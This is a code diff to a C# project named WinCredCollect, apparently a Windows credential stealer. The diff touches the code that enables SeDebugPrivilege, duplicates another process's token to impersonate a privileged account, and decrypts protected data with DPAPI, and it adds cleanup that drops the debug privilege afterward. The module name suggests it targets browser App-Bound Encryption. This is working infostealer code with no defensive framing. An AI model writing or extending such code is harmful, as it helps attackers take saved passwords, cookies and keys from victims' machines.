@@ -68,8 +68,16 @@ namespace WinCredCollect.Crypto.Abe
             try
             {
                 byte[] intermediate = Dpapi.CryptUnprotect(encryptedData);
-                if (gotSystem) Privilege.RevertToSelf();
-                gotSystem = false;
+                if (gotSystem)
+                {
+                    Privilege.RevertToSelf();
+                    gotSystem = false;
+                }
+                if (elevated)
+                {
+                    Privilege.DisableDebugPrivilege();
+                    elevated = false;
+                }
 
                 if (intermediate == null || intermediate.Length == 0)
                     return null;
@@ -79,18 +87,26 @@ namespace WinCredCollect.Crypto.Abe
             finally
             {
                 if (gotSystem) Privilege.RevertToSelf();
+                if (elevated) Privilege.DisableDebugPrivilege();
             }
         }
     }
 
     internal static class Privilege
     {
+        private const uint TOKEN_ADJUST_PRIVILEGES = 0x0020;
+        private const uint TOKEN_QUERY = 0x0008;
+        private const uint PROCESS_QUERY_INFORMATION = 0x0400;
+        private const uint PROCESS_QUERY_LIMITED_INFORMATION = 0x1000;
+        private const uint TOKEN_DUPLICATE = 0x0002;
+        private const int SecurityImpersonation = 2;
+
         public static bool EnableDebugPrivilege()
         {
             try
             {
                 IntPtr hToken;
-                if (!OpenProcessToken(GetCurrentProcess(), 0x0020 | 0x0008, out hToken))
+                if (!OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, out hToken))
                     return false;
                 try
                 {
@@ -98,6 +114,31 @@ namespace WinCredCollect.Crypto.Abe
                     tp.Count = 1;
                     tp.Luid = 0;
                     tp.Attr = 0x00000002; // SE_PRIVILEGE_ENABLED
+                    if (!LookupPrivilegeValue(null, "SeDebugPrivilege", ref tp.Luid))
+                        return false;
+                    return AdjustTokenPrivileges(hToken, false, ref tp, 0, IntPtr.Zero, IntPtr.Zero);
+                }
+                finally
+                {
+                    CloseHandle(hToken);
+                }
+            }
+            catch { return false; }
+        }
+
+        public static bool DisableDebugPrivilege()
+        {
+            try
+            {
+                IntPtr hToken;
+                if (!OpenProcessToken(GetCurrentProcess(), TOKEN_ADJUST_PRIVILEGES | TOKEN_QUERY, out hToken))
+                    return false;
+                try
+                {
+                    TokPriv1Luid tp;
+                    tp.Count = 1;
+                    tp.Luid = 0;
+                    tp.Attr = 0; // SE_PRIVILEGE_REMOVED
                     if (!LookupPrivilegeValue(null, "SeDebugPrivilege", ref tp.Luid))
                         return false;
                     return AdjustTokenPrivileges(hToken, false, ref tp, 0, IntPtr.Zero, IntPtr.Zero);
@@ -118,18 +159,18 @@ namespace WinCredCollect.Crypto.Abe
                 try
                 {
                     // PROCESS_QUERY_INFORMATION | PROCESS_QUERY_LIMITED_INFORMATION
-                    IntPtr hProc = OpenProcess(0x0400, false, p.Id);
+                    IntPtr hProc = OpenProcess(PROCESS_QUERY_INFORMATION, false, p.Id);
                     if (hProc == IntPtr.Zero)
-                        hProc = OpenProcess(0x1000, false, p.Id);
+                        hProc = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, false, p.Id);
                     if (hProc == IntPtr.Zero) continue;
                     IntPtr hToken;
-                    if (!OpenProcessToken(hProc, 0x0002 | 0x0008, out hToken)) // TOKEN_DUPLICATE | TOKEN_QUERY
+                    if (!OpenProcessToken(hProc, TOKEN_DUPLICATE | TOKEN_QUERY, out hToken))
                     {
                         CloseHandle(hProc);
                         continue;
                     }
                     IntPtr hDup;
-                    if (!DuplicateToken(hToken, 2, out hDup)) // SecurityImpersonation
+                    if (!DuplicateToken(hToken, SecurityImpersonation, out hDup))
                     {
                         CloseHandle(hToken);
                         CloseHandle(hProc);
